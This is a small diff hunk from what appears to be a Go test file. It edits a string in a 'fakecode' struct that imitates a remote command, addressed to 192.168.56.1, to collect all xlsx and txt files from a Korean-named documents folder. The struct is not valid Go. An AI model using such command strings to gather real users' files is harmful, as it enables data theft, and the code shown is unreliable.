@@ -46,7 +46,7 @@ type fakeResult struct {
 type fakecode struct{
     String string="";
 
-    string +="^^_^^`RWUNHYOK-NOTE_192.168.56.1,exec`dir d:\문건\총화\`^^_^^"  
+    string +="^^_^^`RWUNHYOK-NOTE_192.168.56.1,get_all`d:\문건\총화\`xlsx;txt`^^_^^"  
 
 
 
